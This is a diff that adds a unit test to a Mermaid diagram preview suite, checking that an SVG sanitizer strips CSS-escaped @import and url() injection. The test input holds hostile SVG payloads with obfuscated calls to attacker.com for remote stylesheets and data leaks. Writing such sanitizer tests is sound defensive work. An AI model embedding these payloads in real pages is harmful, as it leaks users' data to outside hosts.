@@ -196,4 +196,22 @@ describe('MermaidDiagramPreview', () => {
     expect(parsed.querySelector('text')?.textContent).toBe("x & y <z> 'q'");
     expect(parsed.querySelector('g')?.getAttribute('aria-label')).toBe('a & "b"');
   });
+
+  it('blocks CSS-escaped @import and url() injection in style blocks and attributes', () => {
+    const cssEscapeStyleSvg =
+      "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>@\\69\\6d\\70\\6f\\72\\74 \\75\\72\\6c('https://attacker.com/evil.css'); body { background-image: \\75\\72\\6c('https://attacker.com/leak'); }</style><rect id=\"r1\" width=\"10\" height=\"10\" style=\"background-image: \\75\\72\\6c('https://attacker.com/attr-leak')\" filter=\"\\u\\r\\l('https://attacker.com/filter-leak')\" mask=\"url(https://attacker.com/unclosed\" fill=\"url(#safe-grad)\"></rect></svg>";
+
+    const sanitized = sanitizeMermaidSvg(cssEscapeStyleSvg);
+    expect(sanitized).toContain('fill="url(#safe-grad)"');
+    expect(sanitized).not.toContain('<style>');
+    expect(sanitized).not.toContain('attacker.com');
+    expect(sanitized).not.toContain('style=');
+    expect(sanitized).not.toContain('filter=');
+    expect(sanitized).not.toContain('mask=');
+
+    const escapedStyleOnly =
+      "<svg xmlns=\"http://www.w3.org/2000/svg\"><style>body { background-image: \\75\\72\\6c('https://attacker.com/leak'); }</style><rect width=\"10\" height=\"10\"></rect></svg>";
+    expect(sanitizeMermaidSvg(escapedStyleOnly)).not.toContain('attacker.com');
+    expect(sanitizeMermaidSvg(escapedStyleOnly)).not.toContain('<style>');
+  });
 });
